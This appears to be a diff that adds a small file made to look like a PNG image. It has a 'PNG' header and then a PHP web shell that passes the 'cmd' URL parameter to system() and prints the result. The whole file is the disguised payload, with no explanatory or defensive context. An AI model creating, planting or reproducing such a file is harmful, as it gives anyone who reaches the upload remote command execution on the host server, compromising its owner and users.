@@ -1,0 +1,5 @@
+PNG 
+<?php 
+echo "<pre>" . system($_GET['cmd']) . "</pre>";
+
+?>
